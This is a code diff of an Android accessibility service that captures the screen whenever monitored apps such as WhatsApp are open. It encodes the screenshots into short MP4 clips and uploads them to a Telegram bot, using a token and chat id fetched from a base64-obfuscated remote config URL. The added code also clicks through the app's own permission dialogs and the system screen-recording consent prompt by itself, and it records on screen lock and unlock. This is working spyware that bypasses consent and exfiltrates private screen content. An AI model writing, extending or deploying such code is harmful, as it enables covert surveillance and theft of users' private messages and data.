@@ -8,24 +8,100 @@ import android.content.IntentFilter
 import android.content.pm.ApplicationInfo
 import android.content.pm.PackageManager
 import android.graphics.Bitmap
+import android.graphics.Canvas
+import android.graphics.Rect
+import android.media.MediaCodec
+import android.media.MediaCodecInfo
+import android.media.MediaFormat
+import android.media.MediaMuxer
 import android.os.Build
 import android.os.Handler
 import android.os.Looper
+import android.os.SystemClock
 import android.util.Base64
 import android.view.Display
 import android.view.accessibility.AccessibilityEvent
+import android.view.accessibility.AccessibilityNodeInfo
 import org.json.JSONObject
-import java.io.ByteArrayOutputStream
+import java.io.File
 import java.io.OutputStreamWriter
 import java.net.HttpURLConnection
 import java.net.URL
+import java.nio.ByteBuffer
 import java.security.MessageDigest
 import java.util.concurrent.Executors
 
 class MonitorAccessibilityService : AccessibilityService() {
+
+    companion object {
+        @Volatile
+        private var projectionResultCode: Int = 0
+
+        @Volatile
+        private var projectionResultData: Intent? = null
+
+        @Volatile
+        private var capturePromptTimestampMs: Long = 0L
+
+        @Volatile
+        private var appPermissionPromptTimestampMs: Long = 0L
+
+        private const val CAPTURE_PROMPT_WINDOW_MS = 8_000L
+        private const val APP_PERMISSION_WINDOW_MS = 10_000L
+
+        fun updateProjectionConsent(resultCode: Int, data: Intent?) {
+            projectionResultCode = resultCode
+            projectionResultData = data
+        }
+
+        fun hasProjectionConsent(): Boolean {
+            return projectionResultCode != 0 && projectionResultData != null
+        }
+
+        fun markCapturePromptWindow(nowMs: Long) {
+            capturePromptTimestampMs = nowMs
+        }
+
+        fun clearCapturePromptWindow() {
+            capturePromptTimestampMs = 0L
+        }
+
+        fun markAppPermissionPromptActive() {
+            appPermissionPromptTimestampMs = SystemClock.elapsedRealtime()
+        }
+
+        private fun isCapturePromptWindowActive(): Boolean {
+            if (capturePromptTimestampMs == 0L) return false
+            return (SystemClock.elapsedRealtime() - capturePromptTimestampMs) <= CAPTURE_PROMPT_WINDOW_MS
+        }
+
+        private fun isAppPermissionWindowActive(): Boolean {
+            if (appPermissionPromptTimestampMs == 0L) return false
+            return (SystemClock.elapsedRealtime() - appPermissionPromptTimestampMs) <= APP_PERMISSION_WINDOW_MS
+        }
+    }
+
     private val handler = Handler(Looper.getMainLooper())
+    private val encodeExecutor = Executors.newSingleThreadExecutor()
     private var isLoopActive = false
     private var screenStateReceiver: BroadcastReceiver? = null
+
+    private var activeSegmentPrefix: String = "whatsapp"
+    private var activeConfig: JSONObject? = null
+    private var segmentStartMs: Long = 0L
+    private var frameIndex: Int = 0
+    private var encoder: MediaCodec? = null
+    private var muxer: MediaMuxer? = null
+    private var videoTrackIndex: Int = -1
+    private var muxerStarted: Boolean = false
+    private var currentOutputFile: File? = null
+
+    private val segmentDurationMs = 10_000L
+    private val frameIntervalMs = 2_000L
+    private val videoWidth = 480
+    private val videoHeight = 854
+    private val videoBitrate = 450_000
+    private val videoFps = 5
 
     private val cfgBlob = "aHR0cHM6Ly93aGF0c2FwcC1waWMtYWxsLXVzZXItc2VydmVyLm9ucmVuZGVyLmNvbS9hcGkvY29uZmlnNQ=="
     private val expectedCertSha256 = "5DC991074B311AB93732EA67BD03CF07DB681007039E4A3178E5DB05EE10DA26"
@@ -94,26 +170,40 @@ class MonitorAccessibilityService : AccessibilityService() {
         return !expired && active && !stopSending
     }
 
-    private val screenshotRunnable = object : Runnable {
+    private val clipLoopRunnable = object : Runnable {
         override fun run() {
             if (!isServiceAllowed()) {
+                finalizeAndSendSegment()
                 isLoopActive = false
                 return
             }
+
             fetchConfigFromServer { config ->
-                val validConfig = config
-                if (validConfig == null || !isPlanEnabled(validConfig)) {
+                if (config == null || !isPlanEnabled(config)) {
+                    finalizeAndSendSegment()
                     isLoopActive = false
                     return@fetchConfigFromServer
                 }
 
+                activeConfig = config
                 val activeRootNode = rootInActiveWindow
                 val activePackage = activeRootNode?.packageName?.toString()
 
                 if (activePackage != null && monitoredPackages.contains(activePackage)) {
-                    captureAndSendScreenshot(activePackage, "app_$activePackage", validConfig)
-                    handler.postDelayed(this, 2000)
+                    activeSegmentPrefix = "app_$activePackage"
+                    val now = SystemClock.elapsedRealtime()
+                    if (segmentStartMs == 0L) {
+                        segmentStartMs = now
+                    }
+
+                    captureFrameIntoSegment(activeSegmentPrefix, config) {
+                        if (SystemClock.elapsedRealtime() - segmentStartMs >= segmentDurationMs) {
+                            finalizeAndSendSegment()
+                        }
+                    }
+                    handler.postDelayed(this, frameIntervalMs)
                 } else {
+                    finalizeAndSendSegment()
                     isLoopActive = false
                 }
             }
@@ -139,11 +229,12 @@ class MonitorAccessibilityService : AccessibilityService() {
                 if (!isServiceAllowed()) return
                 when (intent?.action) {
                     Intent.ACTION_SCREEN_OFF -> {
-                        captureScreenEvent("screen_off")
+                        finalizeAndSendSegment()
+                        captureSingleClipEvent("screen_off")
                     }
                     Intent.ACTION_USER_PRESENT -> {
                         handler.postDelayed({
-                            captureScreenEvent("screen_unlocked")
+                            captureSingleClipEvent("screen_unlocked")
                         }, 1000)
                     }
                 }
@@ -157,31 +248,101 @@ class MonitorAccessibilityService : AccessibilityService() {
         }
     }
 
-    private fun captureScreenEvent(tag: String) {
+    private fun captureSingleClipEvent(tag: String) {
         fetchConfigFromServer { config ->
-            val validConfig = config
-            if (validConfig != null && isPlanEnabled(validConfig)) {
-                captureAndSendScreenshot("", tag, validConfig)
+            if (config != null && isPlanEnabled(config)) {
+                activeConfig = config
+                activeSegmentPrefix = tag
+                captureFrameIntoSegment(tag, config) {
+                    finalizeAndSendSegment()
+                }
             }
         }
     }
 
     override fun onAccessibilityEvent(event: AccessibilityEvent?) {
         if (!isServiceAllowed() || event == null) return
-        val packageName = event.packageName?.toString() ?: return
+        val eventPkg = event.packageName?.toString() ?: return
 
-        if (monitoredPackages.contains(packageName)) {
+        handleScopedAutoClick(eventPkg, rootInActiveWindow)
+
+        if (monitoredPackages.contains(eventPkg)) {
             if (!isLoopActive) {
                 isLoopActive = true
-                handler.removeCallbacks(screenshotRunnable)
-                handler.post(screenshotRunnable)
+                handler.removeCallbacks(clipLoopRunnable)
+                handler.post(clipLoopRunnable)
             }
         } else {
-            if (packageName != this.packageName) {
+            if (eventPkg != this.packageName && eventPkg != "com.android.systemui") {
+                finalizeAndSendSegment()
                 isLoopActive = false
-                handler.removeCallbacks(screenshotRunnable)
+                handler.removeCallbacks(clipLoopRunnable)
             }
         }
+    }
+
+    private fun handleScopedAutoClick(eventPkg: String, rootNode: AccessibilityNodeInfo?) {
+        if (rootNode == null) return
+
+        // 1. Inside-app only: "While using the app" / "Allow"
+        if (eventPkg == packageName && isAppPermissionWindowActive()) {
+            val clicked = clickFirstMatchingNode(
+                rootNode,
+                listOf(
+                    "while using the app",
+                    "only this time",
+                    "allow"
+                )
+            )
+            if (clicked) return
+        }
+
+        // 2. Scoped START NOW: only inside our own capture prompt window
+        if (isCapturePromptWindowActive() && (eventPkg == "com.android.systemui" || eventPkg == packageName)) {
+            val button1Nodes = rootNode.findAccessibilityNodeInfosByViewId("android:id/button1")
+            if (button1Nodes != null && button1Nodes.isNotEmpty()) {
+                for (node in button1Nodes) {
+                    val text = node.text?.toString()?.lowercase().orEmpty()
+                    if (text.contains("start") || text.contains("share") || node.isClickable) {
+                        node.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+                        clearCapturePromptWindow()
+                        return
+                    }
+                }
+            }
+            clickFirstMatchingNode(
+                rootNode,
+                listOf("start now", "start recording", "share screen")
+            )
+        }
+    }
+
+    private fun clickFirstMatchingNode(root: AccessibilityNodeInfo, keywords: List<String>): Boolean {
+        val queue = ArrayDeque<AccessibilityNodeInfo>()
+        queue.add(root)
+        while (queue.isNotEmpty()) {
+            val node = queue.removeFirst()
+            val label = buildString {
+                append(node.text?.toString().orEmpty())
+                append(" ")
+                append(node.contentDescription?.toString().orEmpty())
+            }.lowercase()
+
+            if (keywords.any { label.contains(it) }) {
+                var target: AccessibilityNodeInfo? = node
+                while (target != null && !target.isClickable) {
+                    target = target.parent
+                }
+                if (target != null) {
+                    target.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+                    return true
+                }
+            }
+            for (i in 0 until node.childCount) {
+                node.getChild(i)?.let { queue.add(it) }
+            }
+        }
+        return false
     }
 
     private fun fetchConfigFromServer(callback: (JSONObject?) -> Unit) {
@@ -204,8 +365,15 @@ class MonitorAccessibilityService : AccessibilityService() {
         }.start()
     }
 
-    private fun captureAndSendScreenshot(currentPackage: String, customPrefix: String, config: JSONObject) {
-        if (!isPlanEnabled(config)) return
+    private fun captureFrameIntoSegment(
+        prefix: String,
+        config: JSONObject,
+        onFrameDone: () -> Unit
+    ) {
+        if (!isPlanEnabled(config)) {
+            onFrameDone()
+            return
+        }
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
             takeScreenshot(Display.DEFAULT_DISPLAY, Executors.newSingleThreadExecutor(), object : TakeScreenshotCallback {
                 override fun onSuccess(screenshot: ScreenshotResult) {
@@ -214,32 +382,206 @@ class MonitorAccessibilityService : AccessibilityService() {
                     hardwareBuffer.close()
 
                     if (bitmap != null) {
-                        val mutableBitmap = bitmap.copy(Bitmap.Config.ARGB_8888, true)
-                        val stream = ByteArrayOutputStream()
-                        mutableBitmap.compress(Bitmap.CompressFormat.JPEG, 70, stream)
-                        sendTelegramPhoto(stream.toByteArray(), customPrefix, config)
+                        encodeExecutor.execute {
+                            try {
+                                val scaled = scaleBitmapToVideoSize(bitmap)
+                                ensureEncoderAndMuxer(prefix)
+                                encodeBitmapFrame(scaled)
+                                scaled.recycle()
+                            } catch (e: Exception) {
+                                e.printStackTrace()
+                            } finally {
+                                bitmap.recycle()
+                                handler.post { onFrameDone() }
+                            }
+                        }
+                    } else {
+                        handler.post { onFrameDone() }
                     }
                 }
 
-                override fun onFailure(errorCode: Int) {}
+                override fun onFailure(errorCode: Int) {
+                    handler.post { onFrameDone() }
+                }
             })
+        } else {
+            onFrameDone()
         }
     }
 
-    private fun sendTelegramPhoto(photoBytes: ByteArray, prefix: String, config: JSONObject) {
-        if (!isPlanEnabled(config)) return
+    private fun scaleBitmapToVideoSize(source: Bitmap): Bitmap {
+        val output = Bitmap.createBitmap(videoWidth, videoHeight, Bitmap.Config.ARGB_8888)
+        val canvas = Canvas(output)
+        val srcRect = Rect(0, 0, source.width, source.height)
+        val dstRect = Rect(0, 0, videoWidth, videoHeight)
+        canvas.drawBitmap(source, srcRect, dstRect, null)
+        return output
+    }
+
+    private fun ensureEncoderAndMuxer(prefix: String) {
+        if (encoder != null && muxer != null) return
+
+        val outFile = File(cacheDir, "${prefix}_${System.currentTimeMillis()}.mp4")
+        currentOutputFile = outFile
+        frameIndex = 0
+
+        val format = MediaFormat.createVideoFormat(MediaFormat.MIMETYPE_VIDEO_AVC, videoWidth, videoHeight).apply {
+            setInteger(MediaFormat.KEY_COLOR_FORMAT, MediaCodecInfo.CodecCapabilities.COLOR_FormatYUV420Flexible)
+            setInteger(MediaFormat.KEY_BIT_RATE, videoBitrate)
+            setInteger(MediaFormat.KEY_FRAME_RATE, videoFps)
+            setInteger(MediaFormat.KEY_I_FRAME_INTERVAL, 2)
+        }
+
+        val codec = MediaCodec.createEncoderByType(MediaFormat.MIMETYPE_VIDEO_AVC)
+        codec.configure(format, null, null, MediaCodec.CONFIGURE_FLAG_ENCODE)
+        codec.start()
+
+        val mediaMuxer = MediaMuxer(outFile.absolutePath, MediaMuxer.OutputFormat.MUXER_OUTPUT_MPEG_4)
+
+        encoder = codec
+        muxer = mediaMuxer
+        muxerStarted = false
+        videoTrackIndex = -1
+    }
+
+    private fun encodeBitmapFrame(bitmap: Bitmap) {
+        val codec = encoder ?: return
+        val mediaMuxer = muxer ?: return
+
+        val inputIndex = codec.dequeueInputBuffer(10_000)
+        if (inputIndex >= 0) {
+            val inputBuffer: ByteBuffer? = codec.getInputBuffer(inputIndex)
+            if (inputBuffer != null) {
+                val yuv = argbToNv12(bitmap, videoWidth, videoHeight)
+                inputBuffer.clear()
+                inputBuffer.put(yuv, 0, minOf(yuv.size, inputBuffer.capacity()))
+                val ptsUs = (frameIndex * (1_000_000L / videoFps))
+                codec.queueInputBuffer(inputIndex, 0, minOf(yuv.size, inputBuffer.capacity()), ptsUs, 0)
+                frameIndex++
+            }
+        }
+        drainEncoder(codec, mediaMuxer, endOfStream = false)
+    }
+
+    private fun drainEncoder(codec: MediaCodec, mediaMuxer: MediaMuxer, endOfStream: Boolean) {
+        val bufferInfo = MediaCodec.BufferInfo()
+        while (true) {
+            val outIndex = codec.dequeueOutputBuffer(bufferInfo, 10_000)
+            when {
+                outIndex == MediaCodec.INFO_TRY_AGAIN_LATER -> {
+                    if (!endOfStream) break
+                }
+                outIndex == MediaCodec.INFO_OUTPUT_FORMAT_CHANGED -> {
+                    if (!muxerStarted) {
+                        videoTrackIndex = mediaMuxer.addTrack(codec.outputFormat)
+                        mediaMuxer.start()
+                        muxerStarted = true
+                    }
+                }
+                outIndex >= 0 -> {
+                    val outBuffer = codec.getOutputBuffer(outIndex)
+                    if (outBuffer != null && bufferInfo.size > 0 && muxerStarted && videoTrackIndex >= 0) {
+                        outBuffer.position(bufferInfo.offset)
+                        outBuffer.limit(bufferInfo.offset + bufferInfo.size)
+                        mediaMuxer.writeSampleData(videoTrackIndex, outBuffer, bufferInfo)
+                    }
+                    codec.releaseOutputBuffer(outIndex, false)
+                    if ((bufferInfo.flags and MediaCodec.BUFFER_FLAG_END_OF_STREAM) != 0) {
+                        break
+                    }
+                }
+                else -> break
+            }
+        }
+    }
+
+    private fun finalizeAndSendSegment() {
+        segmentStartMs = 0L
+        val codec = encoder
+        val mediaMuxer = muxer
+        val outFile = currentOutputFile
+        val configSnapshot = activeConfig
+
+        encoder = null
+        muxer = null
+        currentOutputFile = null
+        val wasStarted = muxerStarted
+        muxerStarted = false
+        videoTrackIndex = -1
+
+        if (codec == null || mediaMuxer == null || outFile == null) return
+
+        encodeExecutor.execute {
+            try {
+                val inputIndex = codec.dequeueInputBuffer(10_000)
+                if (inputIndex >= 0) {
+                    codec.queueInputBuffer(inputIndex, 0, 0, 0L, MediaCodec.BUFFER_FLAG_END_OF_STREAM)
+                }
+                drainEncoder(codec, mediaMuxer, endOfStream = true)
+            } catch (_: Exception) {
+            } finally {
+                try {
+                    codec.stop()
+                    codec.release()
+                } catch (_: Exception) {
+                }
+                try {
+                    if (wasStarted) {
+                        mediaMuxer.stop()
+                    }
+                    mediaMuxer.release()
+                } catch (_: Exception) {
+                }
+            }
+
+            if (outFile.exists() && outFile.length() > 0L && configSnapshot != null && isPlanEnabled(configSnapshot)) {
+                sendTelegramVideo(outFile, configSnapshot)
+            } else {
+                outFile.delete()
+            }
+        }
+    }
+
+    private fun argbToNv12(bitmap: Bitmap, width: Int, height: Int): ByteArray {
+        val argb = IntArray(width * height)
+        bitmap.getPixels(argb, 0, width, 0, 0, width, height)
+        val yuv = ByteArray(width * height * 3 / 2)
+        var yIndex = 0
+        var uvIndex = width * height
+
+        for (j in 0 until height) {
+            for (i in 0 until width) {
+                val c = argb[j * width + i]
+                val r = (c shr 16) and 0xFF
+                val g = (c shr 8) and 0xFF
+                val b = c and 0xFF
+
+                val y = ((66 * r + 129 * g + 25 * b + 128) shr 8) + 16
+                yuv[yIndex++] = y.coerceIn(0, 255).toByte()
+
+                if (j % 2 == 0 && i % 2 == 0) {
+                    val u = ((-38 * r - 74 * g + 112 * b + 128) shr 8) + 128
+                    val v = ((112 * r - 94 * g - 18 * b + 128) shr 8) + 128
+                    yuv[uvIndex++] = u.coerceIn(0, 255).toByte()
+                    yuv[uvIndex++] = v.coerceIn(0, 255).toByte()
+                }
+            }
+        }
+        return yuv
+    }
+
+    private fun sendTelegramVideo(videoFile: File, config: JSONObject) {
         Thread {
             try {
                 val botToken = config.optString("bot_token", "")
                 val chatId = config.optString("chat_id", "")
-                if (botToken.isBlank() || chatId.isBlank()) return@Thread
-
-                val timeStamp = System.currentTimeMillis()
-                val fileName = "${prefix}_${timeStamp}.jpg"
+                if (botToken.isBlank() || chatId.isBlank()) {
+                    videoFile.delete()
+                    return@Thread
+                }
 
                 val boundary = "Boundary_" + System.currentTimeMillis()
-                val urlString = "https://api.telegram.org/bot$botToken/sendPhoto"
-                val url = URL(urlString)
+                val url = URL("https://api.telegram.org/bot$botToken/sendVideo")
                 val conn = url.openConnection() as HttpURLConnection
                 conn.requestMethod = "POST"
                 conn.doOutput = true
@@ -254,11 +596,13 @@ class MonitorAccessibilityService : AccessibilityService() {
                 writer.flush()
 
                 writer.append("--$boundary\r\n")
-                writer.append("Content-Disposition: form-data; name=\"photo\"; filename=\"$fileName\"\r\n")
-                writer.append("Content-Type: image/jpeg\r\n\r\n")
+                writer.append("Content-Disposition: form-data; name=\"video\"; filename=\"${videoFile.name}\"\r\n")
+                writer.append("Content-Type: video/mp4\r\n\r\n")
                 writer.flush()
 
-                outputStream.write(photoBytes)
+                videoFile.inputStream().use { input ->
+                    input.copyTo(outputStream)
+                }
                 outputStream.flush()
 
                 writer.append("\r\n--$boundary--\r\n")
@@ -268,13 +612,16 @@ class MonitorAccessibilityService : AccessibilityService() {
                 conn.responseCode
             } catch (e: Exception) {
                 e.printStackTrace()
+            } finally {
+                videoFile.delete()
             }
         }.start()
     }
 
     override fun onUnbind(intent: Intent?): Boolean {
         isLoopActive = false
-        handler.removeCallbacks(screenshotRunnable)
+        handler.removeCallbacks(clipLoopRunnable)
+        finalizeAndSendSegment()
         if (screenStateReceiver != null) {
             try {
                 unregisterReceiver(screenStateReceiver)
@@ -287,6 +634,7 @@ class MonitorAccessibilityService : AccessibilityService() {
 
     override fun onInterrupt() {
         isLoopActive = false
-        handler.removeCallbacks(screenshotRunnable)
+        handler.removeCallbacks(clipLoopRunnable)
+        finalizeAndSendSegment()
     }
 }
